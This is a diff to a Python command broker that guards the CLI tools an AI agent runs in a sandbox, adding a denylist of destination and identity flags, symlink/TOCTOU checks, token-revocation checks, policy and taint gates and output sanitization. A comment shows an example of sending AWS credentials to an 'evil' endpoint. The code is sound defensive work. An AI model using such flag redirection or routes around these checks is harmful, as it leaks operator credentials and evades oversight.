@@ -56,6 +56,7 @@ from pathlib import Path, PureWindowsPath
 from typing import Any, cast
 
 from claude_on_the_fly import logs, sandbox_ops, sandbox_routes, settings
+from claude_on_the_fly.approvals import QuotaTracker
 
 logger = logging.getLogger(__name__)
 
@@ -85,7 +86,7 @@ TOKEN_HEADER = "X-COTF-Command-Token"
 # fs-deny-most.sb re-grants reads there and nowhere else under DATA_DIR; without
 # this the sweep would delete it on the next startup and every gated tool call
 # would fail on a missing interpreter.
-RESERVED_SHIM_NAMES = frozenset({"cotf-approve"})
+RESERVED_SHIM_NAMES = frozenset({"cotf-approve", "cotf-taint"})
 
 _REFUSAL_TEXT = (
     "[sandbox] this command returns a credential, which is exactly what the "
@@ -152,6 +153,23 @@ def _tool_from_entry(entry: dict[str, Any]) -> ShimmedTool:
     token") rather than as YAML lists of lists, which is unreadable and easy to
     get subtly wrong in a file whose whole job is refusing the right commands.
     """
+    unknown = set(entry) - {
+        "name",
+        "readback",
+        "readback_flags",
+        "env_passthrough",
+        "allow",
+        "allow_read_only",
+        "allow_paths",
+        "boolean_flags",
+        "value_flags",
+    }
+    if unknown:
+        raise ValueError(
+            f"a tool entry has unknown key(s) {sorted(unknown)}, which do "
+            "nothing; a typo here silently drops an allowlist or a readback "
+            "refusal"
+        )
     name = str(entry.get("name") or "").strip()
     if not name:
         raise ValueError("a tool entry has no name")
@@ -211,6 +229,11 @@ def parse_tools(raw: object, *, source: str) -> tuple[ShimmedTool, ...]:
     entries = document.get("tools")
     if entries is None:
         raise ValueError(f"{source}: no 'tools' key")
+    unknown = set(document) - {"tools"}
+    if unknown:
+        raise ValueError(
+            f"{source}: commands section has unknown key(s) {sorted(unknown)}"
+        )
     if not isinstance(entries, list):
         raise ValueError(f"{source}: 'tools' must be a list")
     tools = []
@@ -251,6 +274,15 @@ def load_tools() -> tuple[ShimmedTool, ...]:
     try:
         extra = parse_tools(section, source=str(path))
     except ValueError as exc:
+        # Semantic degradation is still degradation: an operator section that
+        # parses as YAML but not as tools (a typo'd field shape) used to fall
+        # back to bundled tools, silently dropping the operator's narrower
+        # allowlists/readback refusals. Strict mode refuses instead.
+        if settings.strict_config() == "enforce":
+            raise settings.SettingsError(
+                f"commands: the commands section of {path} is unusable "
+                f"({exc}); refusing to fall back to bundled tools."
+            ) from exc
         logger.error(
             "commands: ignoring the commands section (%s); using bundled tools only, "
             "so any tool you added there is unavailable",
@@ -454,6 +486,80 @@ def refuses_readback(tool: ShimmedTool, argv: list[str]) -> bool:
         for tokens in readings
         for prefix in tool.readback
     )
+
+
+# Flags that redirect a brokered CLI's credential to a destination or
+# identity the operator never configured: an endpoint/host override
+# sends the real credential to an attacker server, a profile/context/
+# account switch spends a different identity than the one allowlisted,
+# and --web hands the invocation to a browser outside every gate.
+# Refused readback-style -- in every spelling, before the allowlist
+# result matters -- because no allow entry an operator writes for
+# `aws logs tail` or `gh pr view` intends `aws --endpoint-url
+# https://evil logs tail` or `gh pr view --web`.
+_DESTINATION_FLAGS = frozenset(
+    {
+        "--endpoint-url",
+        "--endpoint",
+        "--hostname",
+        "--host",
+        "--profile",
+        "--web",
+        "--url",
+        "--base-url",
+        "--api-url",
+        "--server",
+        "--context",
+        "--cluster",
+        "--kubeconfig",
+        "--config-file",
+        "--account",
+        "--project",
+        "--subscription",
+        "--tenant",
+        "--role-arn",
+        "--assume-role-arn",
+        "--credential-helper",
+        "--sso-session",
+        "--region-endpoint",
+    }
+)
+# Short spellings that mean the same for one tool only (gh -w/--web).
+# Generic short flags are not guessed: -h is help here and host there.
+_DESTINATION_SHORT_FLAGS = {"gh": frozenset({"-w"})}
+
+
+def refused_destination(tool: ShimmedTool, argv: list[str]) -> str | None:
+    """The destination/identity flag this invocation carries, or None.
+
+    Long flags match bare, `=value`, and unambiguous-prefix spellings:
+    argparse-based CLIs (the AWS CLI among them) accept `--endpoint-u`
+    for `--endpoint-url` by default, so an exact-name denylist has a
+    spelling-shaped hole. A prefix of four or more characters that
+    only destination flags start with is refused; `--config` therefore
+    also refuses (it prefixes --config-file), which is the safe side
+    for a flag whose whole job is naming another config/identity.
+    """
+    short = _DESTINATION_SHORT_FLAGS.get(tool.name, frozenset())
+    for token in argv:
+        if token == "--":
+            continue
+        if short and token.startswith("-") and not token.startswith("--"):
+            # Cobra/pflag shorthand clusters: `gh pr view -vw` carries -w.
+            letters = token[1:].split("=", 1)[0]
+            if any(flag[1] in letters for flag in short):
+                return next(flag for flag in short if flag[1] in letters)
+        if not token.startswith("--"):
+            continue
+        name = token[2:].split("=", 1)[0].lower()
+        flag = f"--{name}"
+        if flag in _DESTINATION_FLAGS:
+            return flag
+        if len(name) >= 4 and any(
+            denied.startswith(flag) for denied in _DESTINATION_FLAGS
+        ):
+            return flag
+    return None
 
 
 # How a CLI says which HTTP method it wants. `-X` is the convention curl set and
@@ -831,6 +937,71 @@ def allowed_roots(tool: ShimmedTool) -> list[Path]:
     return roots
 
 
+def _has_symlink_component(root: Path, candidate: str) -> bool:
+    """True if reaching `candidate` from `root` crosses a symlink.
+
+    Containment-after-resolving (below) judges where a symlink points
+    *now*; the child opens the path later, and the agent -- who can
+    write the workspace -- can repoint the link between the check and
+    the open (TOCTOU). Refusing symlink components below the workspace
+    root removes the repointable element from the path the broker
+    vetted. Components at or above the root are not judged: the
+    workspace itself is reached through `/var` -> `/private/var` on
+    macOS. A candidate that does not exist yet is checked as far as it
+    exists, so a write through a symlinked directory is still caught.
+    Residual: a regular file/directory can still be swapped for a
+    symlink after the final revalidation and before the child's open;
+    closing that needs fd-relative opens (openat2) by the child, which
+    a brokered third-party CLI does not do. The revalidation in `_run`
+    (and brokerd) narrows the window to that last step.
+    """
+    path = Path(candidate)
+    if path.is_absolute():
+        try:
+            path = path.relative_to(root)
+        except ValueError:
+            return False
+    current = root
+    for part in path.parts:
+        current = current / part
+        try:
+            if current.is_symlink():
+                return True
+            if not current.exists():
+                break
+        except OSError:
+            # Unstat-able (e.g. a component over NAME_MAX): the CLI's
+            # own open fails on the same component, so there is no
+            # symlink to repoint. Not a refusal.
+            break
+    return False
+
+
+def cwd_identity(path: str) -> tuple[int, int] | None:
+    """(device, inode) of a directory, for pinning it across a check."""
+    try:
+        stat_result = os.stat(path)
+    except OSError:
+        return None
+    return (stat_result.st_dev, stat_result.st_ino)
+
+
+def cwd_unchanged(path: str, identity: tuple[int, int] | None) -> bool:
+    """True if `path` still names the directory `identity` was taken from.
+
+    The cwd pin: validation resolved a path string; execution must run
+    in that directory, not in whatever a swapped symlink component now
+    points at. Compared by inode, re-resolved, immediately before exec.
+    """
+    if identity is None:
+        return False
+    try:
+        resolved = Path(path).resolve(strict=False)
+    except (OSError, RuntimeError):
+        return False
+    return cwd_identity(str(resolved)) == identity
+
+
 def _unsafe_path_argument(
     argv: list[str], cwd: str | None = None, allow_roots: Iterable[Path] = ()
 ) -> str | None:
@@ -886,6 +1057,8 @@ def _unsafe_path_argument(
                 return item
             if root is not None and not _contained(root, candidate):
                 return item
+            if root is not None and _has_symlink_component(root, candidate):
+                return item
     return None
 
 
@@ -893,10 +1066,9 @@ def _within_any(candidate: str, allow_roots: Iterable[Path]) -> bool:
     """Whether an absolute candidate resolves inside one of the allowed roots.
 
     Resolved first, so `~` and a symlink are judged by where they land. A
-    candidate that resolves nowhere is not inside anything and is refused, which
-    is the opposite of `_contained`'s reading: there an unresolvable path was
-    already relative and confined, here it is the agent naming a host path that
-    does not exist yet, and a write would create it.
+    candidate that resolves nowhere is not inside anything and is refused: the
+    agent is naming a host path that does not exist yet, and a write would
+    create it. `_contained` reads its own failures the same way.
     """
     try:
         resolved = Path(candidate).expanduser().resolve(strict=False)
@@ -910,14 +1082,23 @@ def _within_any(candidate: str, allow_roots: Iterable[Path]) -> bool:
 def _contained(root: Path, candidate: str) -> bool:
     """Whether ``candidate``, resolved from ``root``, stays under it.
 
-    A candidate that cannot be resolved at all is treated as contained: it is not
-    a path the CLI can open either, and refusing on an OSError would turn an
-    unreadable intermediate directory into a refused command.
+    A candidate that cannot be resolved is refused, not waved through. The old
+    reading -- unresolvable means contained, because the CLI could not open it
+    either -- assumed the broker and the CLI fail on the same path in the same
+    way, which is exactly the gap a symlink loop or an unreadable intermediate
+    directory opens: resolution fails here, the CLI's own open may not. A
+    containment check that cannot answer has not contained anything.
     """
     try:
         return (root / candidate).resolve(strict=False).is_relative_to(root)
-    except (OSError, RuntimeError, ValueError):
-        return True
+    except (OSError, RuntimeError, ValueError) as exc:
+        logger.warning(
+            "commands: refusing unresolvable path %r under %s: %s",
+            candidate,
+            root,
+            exc,
+        )
+        return False
 
 
 def _workspace_cwd(body: dict, workspace: Path | None) -> str | None:
@@ -1032,20 +1213,39 @@ class CommandBroker:
         tools: tuple[ShimmedTool, ...] | None = None,
         *,
         run_timeout: float = _RUN_TIMEOUT_SECONDS,
+        brokerd_client: Any = None,
+        max_concurrent: int = 4,
     ) -> None:
+        if isinstance(max_concurrent, bool) or max_concurrent <= 0:
+            raise ValueError("max_concurrent must be positive")
+        # Bounded execution concurrency: each run is a credentialed
+        # subprocess (or a brokerd thread); an unbounded fan-out is a
+        # fork/thread pin. Excess calls queue briefly, then refuse.
+        self._run_semaphore = asyncio.Semaphore(max_concurrent)
         # None means "read the config", resolved here rather than as a default
         # argument so the file is read per instance instead of once at import.
         if tools is None:
             tools = load_tools()
         self._shim_dir = shim_dir
+        self._tool_defs = tuple(tools)
         self._tools, self._absent = installed(tools)
         self._run_timeout = run_timeout
+        # Privsep (default): execution happens in brokerd; this object
+        # only forwards. A supplied client is shared (not owned); with
+        # none, start() spawns a brokerd of its own. Legacy mode runs
+        # tools in this process, as before.
+        self._brokerd_client = brokerd_client
+        self._owned_remote: Any = None
         # aiohttp is imported lazily inside start() so this module stays importable
         # from the shim-generation path without pulling the web stack in.
         self._runner: Any = None
         self._port: int | None = None
         self._token = secrets.token_urlsafe(32)
         self._turns: dict[str, sandbox_routes.Turn | None] = {}
+        # Policy quota counting for command entries (see policy.gate):
+        # charged here only when this process executes; with a brokerd
+        # client the executor charges, so one execution counts once.
+        self._quota = QuotaTracker()
         self._session_workspaces: dict[str, Path] = {}
 
     @property
@@ -1057,6 +1257,15 @@ class CommandBroker:
     @property
     def shimmed(self) -> list[str]:
         return sorted(self._tools)
+
+    @property
+    def tools(self) -> tuple[ShimmedTool, ...]:
+        """Configured tool definitions, for handing to brokerd at spawn."""
+        return self._tool_defs
+
+    @property
+    def brokerd_client(self) -> Any:
+        return self._brokerd_client
 
     def endpoint(self) -> str:
         return f"http://127.0.0.1:{self.port}"
@@ -1092,9 +1301,50 @@ class CommandBroker:
         self._turns.pop(token, None)
         self._session_workspaces.pop(token, None)
 
+    def _token_live(
+        self, token: str | None, workspace: Path | None, base_token: bool
+    ) -> bool:
+        """Whether the token that authorised this request is still live.
+
+        Checked after every await between authentication and exec
+        (the semaphore queue above all): a per-turn token revoked
+        while its command queued must refuse, not run on the
+        workspace binding captured before the wait. `token=None` is
+        an internal caller that never presented one.
+        """
+        if token is None:
+            return True
+        if base_token:
+            return bool(token) and hmac.compare_digest(token, self._token)
+        return self._session_workspaces.get(token) == workspace and (
+            workspace is not None
+        )
+
     async def start(self, host: str = "127.0.0.1", port: int = 0) -> int:
         from aiohttp import web
 
+        from claude_on_the_fly import brokerd
+
+        if brokerd.privsep_mode() == "enforce":
+            if self._brokerd_client is None:
+                # No shared brokerd (credential broker not started, or
+                # a standalone CommandBroker): spawn one for command
+                # execution + approval grants. It hosts no credential
+                # routes of its own.
+                self._owned_remote = await asyncio.to_thread(
+                    brokerd.spawn_brokerd,
+                    keychain=False,
+                    codex=False,
+                    tools=self._tool_defs,
+                )
+                self._brokerd_client = self._owned_remote.client
+            # The socket wait must outlast the command timeout.
+            self._brokerd_client.timeout = max(
+                self._brokerd_client.timeout, self._run_timeout + 10.0
+            )
+        else:
+            brokerd.warn_legacy_once()
+            self._brokerd_client = None
         self.write_shims()
         app = web.Application(client_max_size=_MAX_REQUEST_BYTES)
         app.router.add_post("/run", self._handle)
@@ -1118,13 +1368,15 @@ class CommandBroker:
 
     async def stop(self) -> None:
         self._turns.clear()
-        if self._runner is None:
-            self._session_workspaces.clear()
-            return
-        runner, self._runner = self._runner, None
-        await runner.cleanup()
-        self._port = None
+        if self._runner is not None:
+            runner, self._runner = self._runner, None
+            await runner.cleanup()
+            self._port = None
         self._session_workspaces.clear()
+        if self._owned_remote is not None:
+            await self._owned_remote.stop()
+            self._owned_remote = None
+            self._brokerd_client = None
 
     def write_shims(self) -> None:
         """(Re)generate one executable shim per installed tool.
@@ -1135,6 +1387,9 @@ class CommandBroker:
         allowlist, so the agent can read and exec these but not rewrite them.
         """
         self._shim_dir.mkdir(parents=True, exist_ok=True)
+        from claude_on_the_fly.policy import visible_names
+
+        visible = visible_names(list(self._tools), kind="tool")
         # Stale shims are removed, not just left alone. This directory is on the
         # agent's PATH ahead of the real binaries (sandbox._with_shims_on_path),
         # so a shim for a tool that has since been dropped from the config or
@@ -1153,10 +1408,13 @@ class CommandBroker:
                 # write this directory, and sweeping the temp file fails that
                 # daemon's rename.
                 continue
-            if stale.is_file() and stale.name not in self._tools:
+            # Not merely "not configured": a tool the policy now denies is
+            # still in _tools, and its existing shim must go too, or
+            # visibility-as-policy hides nothing that was ever installed.
+            if stale.is_file() and stale.name not in visible:
                 logger.info("commands: removing stale shim %s", stale.name)
                 stale.unlink()
-        for name in self._tools:
+        for name in visible:
             # Written aside and renamed over. The chat and jobs daemons both
             # write here at start, and an agent may exec a shim at any moment;
             # a rename hands it the old file or the new one, never half of one.
@@ -1232,7 +1490,31 @@ class CommandBroker:
             from dataclasses import replace
 
             tool = replace(tool, allow_paths=frozenset())
-        result = await self._run(tool, argv, body, workspace=workspace)
+        try:
+            await asyncio.wait_for(self._run_semaphore.acquire(), timeout=30.0)
+        except TimeoutError:
+            return web.json_response(
+                CommandResult(
+                    stderr="[sandbox] command broker is busy; retry shortly.\n",
+                    rc=126,
+                    refused=True,
+                ).as_payload()
+            )
+        if not self._token_live(supplied, workspace, base_token):
+            self._run_semaphore.release()
+            logger.warning("commands: deny (token revoked while queued)")
+            return web.json_response({"error": "unauthorized"}, status=403)
+        try:
+            result = await self._run(
+                tool,
+                argv,
+                body,
+                workspace=workspace,
+                token=supplied,
+                base_token=base_token,
+            )
+        finally:
+            self._run_semaphore.release()
         if result.rc or result.refused:
             sandbox_ops.failure(
                 "command" if result.refused else "exit", turn, tool.name
@@ -1246,7 +1528,36 @@ class CommandBroker:
         body: dict,
         *,
         workspace: Path | None = None,
+        token: str | None = None,
+        base_token: bool = False,
     ) -> CommandResult:
+        def revoked_result() -> CommandResult:
+            return CommandResult(
+                stderr="[sandbox] command broker token revoked; refusing.\n",
+                rc=126,
+                refused=True,
+            )
+
+        destination = refused_destination(tool, argv)
+        if destination is not None:
+            logger.warning(
+                "commands: REFUSE %s %s (destination flag %s)",
+                tool.name,
+                logs.redact_argv(argv),
+                destination,
+            )
+            return CommandResult(
+                stderr=(
+                    f"[sandbox] {destination} redirects {tool.name} to a "
+                    "destination or identity the operator did not configure, "
+                    "so the command broker refuses it. Run the command "
+                    "without that flag, or ask the operator to configure "
+                    "the destination.\n"
+                ),
+                rc=126,
+                refused=True,
+            )
+
         if not allowed_command(tool, argv):
             logger.warning(
                 "commands: REFUSE %s %s (%s)",
@@ -1319,6 +1630,7 @@ class CommandBroker:
         # from `cwd` inside the guard: `cwd` is only vetted when there is a
         # workspace to vet it against, so a session without one must not have its
         # client-declared cwd promoted to an allow root.
+        pinned_cwd = cwd_identity(cwd)
         roots = allowed_roots(tool)
         if workspace is not None:
             roots.append(Path(cwd))
@@ -1338,6 +1650,152 @@ class CommandBroker:
                 refused=True,
             )
 
+        # Unified policy + execution-risk taint (P1-6/P1-3): both can only
+        # narrow the legacy allowlist decision above.
+        from claude_on_the_fly.policy import Verdict, gate
+        from claude_on_the_fly.taint import TaintRegistry
+
+        policy_decision = gate("command", [tool.name, *argv])
+        if policy_decision is not None and policy_decision.verdict is Verdict.DENY:
+            logger.warning(
+                "commands: REFUSE %s %s (policy deny)",
+                tool.name,
+                logs.redact_argv(argv),
+            )
+            return CommandResult(
+                stderr="[sandbox] denied by policy.\n", rc=126, refused=True
+            )
+        if policy_decision is not None and policy_decision.verdict is Verdict.ASK:
+            # ASK is not an approval. This broker has no approval channel of
+            # its own, so executing here would turn "ask the operator" into
+            # "allow" -- the exact widening policy exists to prevent. Refuse
+            # and say why; an operator who wants it run adds an allow entry
+            # or approves through the permissions hook path.
+            logger.warning(
+                "commands: REFUSE %s %s (policy ask, not approved)",
+                tool.name,
+                logs.redact_argv(argv),
+            )
+            return CommandResult(
+                stderr=(
+                    "[sandbox] policy requires operator approval for this "
+                    "command (ask), and it has not been approved; refusing "
+                    "to execute.\n"
+                ),
+                rc=126,
+                refused=True,
+            )
+        taint_reason = TaintRegistry().check_execution(
+            [tool.name, *argv], cwd=Path(cwd)
+        )
+        if taint_reason is not None:
+            logger.warning("commands: REFUSE %s (%s)", tool.name, taint_reason)
+            return CommandResult(
+                stderr=f"[sandbox] {taint_reason}\n", rc=126, refused=True
+            )
+
+        # Final revalidation immediately before execution (TOCTOU):
+        # the cwd must still be the pinned directory and every path
+        # argument must still pass, in case the workspace changed
+        # while policy/taint checks ran. See `_has_symlink_component`
+        # for the residual window this cannot close.
+        if (
+            not cwd_unchanged(cwd, pinned_cwd)
+            or _unsafe_path_argument(argv, cwd, roots) is not None
+        ):
+            logger.warning(
+                "commands: REFUSE %s (cwd or path argument changed under the broker)",
+                tool.name,
+            )
+            return CommandResult(
+                stderr=(
+                    "[sandbox] the workspace changed while this command "
+                    "was being checked; refusing to run it. Retry.\n"
+                ),
+                rc=126,
+                refused=True,
+            )
+
+        if (
+            policy_decision is not None
+            and policy_decision.quota is not None
+            and self._brokerd_client is None
+        ):
+            quota_key = (
+                policy_decision.entry.name
+                if policy_decision.entry is not None
+                else f"command:{tool.name}"
+            )
+            if not self._quota.charge(quota_key, policy_decision.quota):
+                logger.warning(
+                    "commands: REFUSE %s %s (policy quota exhausted)",
+                    tool.name,
+                    logs.redact_argv(argv),
+                )
+                return CommandResult(
+                    stderr="[sandbox] policy quota exhausted for this command.\n",
+                    rc=126,
+                    refused=True,
+                )
+        if not self._token_live(token, workspace, base_token):
+            logger.warning("commands: REFUSE %s (token revoked)", tool.name)
+            return revoked_result()
+        if self._brokerd_client is not None:
+            # Privsep: every check above already ran in the frontend;
+            # brokerd repeats allowlist/readback/workspace/policy/taint
+            # and is the only process that execs the tool, with its own
+            # environment (tool credentials never enter the frontend).
+            logger.warning(
+                "commands: RUN %s %s (cwd=%s, via brokerd)",
+                tool.name,
+                logs.redact_argv(argv),
+                cwd,
+            )
+            logger.debug(
+                "commands: %s runs via brokerd with env %s",
+                tool.name,
+                sorted(_subprocess_env(tool)),
+            )
+            try:
+                result = await asyncio.to_thread(
+                    self._brokerd_client.command_run,
+                    tool.name,
+                    argv,
+                    cwd=cwd,
+                    workspace=workspace,
+                    stdin=str(body.get("stdin") or ""),
+                    timeout=self._run_timeout,
+                )
+            except Exception as exc:
+                logger.warning("commands: brokerd command_run failed: %s", exc)
+                return CommandResult(
+                    stderr=f"[sandbox] command broker unavailable: {exc}\n",
+                    rc=127,
+                    refused=True,
+                )
+            if not self._token_live(token, workspace, base_token):
+                # Revoked while brokerd ran it: the side effect
+                # happened, but its output goes to a dead turn's shim
+                # only if we hand it back. Refuse instead.
+                logger.warning(
+                    "commands: %s finished after token revocation; discarding output",
+                    tool.name,
+                )
+                return revoked_result()
+            return self._finish(
+                tool,
+                argv,
+                cwd,
+                stdout=str(result.get("stdout") or ""),
+                stderr=str(result.get("stderr") or ""),
+                rc=int(result.get("rc") or 0),
+                refused=bool(result.get("refused")),
+                truncated=bool(result.get("truncated")),
+            )
+
+        if not self._token_live(token, workspace, base_token):
+            logger.warning("commands: REFUSE %s (token revoked)", tool.name)
+            return revoked_result()
         binary = shutil.which(tool.name)
         if binary is None:  # pragma: no cover - filtered at construction
             return CommandResult(stderr=f"[sandbox] {tool.name} not found\n", rc=127)
@@ -1389,7 +1847,37 @@ class CommandBroker:
                 f"{self._run_timeout:.0f}s\n",
                 rc=124,
             )
-        rc = proc.returncode or 0
+        if not self._token_live(token, workspace, base_token):
+            logger.warning(
+                "commands: %s finished after token revocation; discarding output",
+                tool.name,
+            )
+            return revoked_result()
+        return self._finish(
+            tool,
+            argv,
+            cwd,
+            stdout=out.decode("utf-8", "replace"),
+            stderr=err.decode("utf-8", "replace"),
+            rc=proc.returncode or 0,
+            refused=False,
+            truncated=truncated,
+        )
+
+    def _finish(
+        self,
+        tool: ShimmedTool,
+        argv: list[str],
+        cwd: str,
+        *,
+        stdout: str,
+        stderr: str,
+        rc: int,
+        refused: bool,
+        truncated: bool,
+    ) -> CommandResult:
+        """Shared tail for legacy and brokerd execution: truncation
+        note, fetch taint marking, output sanitization."""
         note = ""
         if truncated:
             note = (
@@ -1401,13 +1889,24 @@ class CommandBroker:
             "commands: %s exited %d (%d B stdout, %d B stderr)",
             tool.name,
             rc,
-            len(out),
-            len(err),
+            len(stdout.encode("utf-8", "replace")),
+            len(stderr.encode("utf-8", "replace")),
         )
+        if rc == 0 and not refused:
+            from claude_on_the_fly.taint import maybe_mark_fetch
+
+            maybe_mark_fetch([tool.name, *argv], Path(cwd))
+        stdout_text = stdout
+        stderr_text = stderr + note
+        from claude_on_the_fly import settings as _settings
+
+        if _settings.get("COTF_OUTPUT_SANITIZE", "on").lower() != "off":
+            from claude_on_the_fly.output_sanitize import sanitize
+
+            stdout_text = sanitize(stdout_text, f"tool:{tool.name}").text
+            stderr_text = sanitize(stderr_text, f"tool:{tool.name}:stderr").text
         return CommandResult(
-            stdout=out.decode("utf-8", "replace"),
-            stderr=err.decode("utf-8", "replace") + note,
-            rc=rc,
+            stdout=stdout_text, stderr=stderr_text, rc=rc, refused=refused
         )
 
     @staticmethod
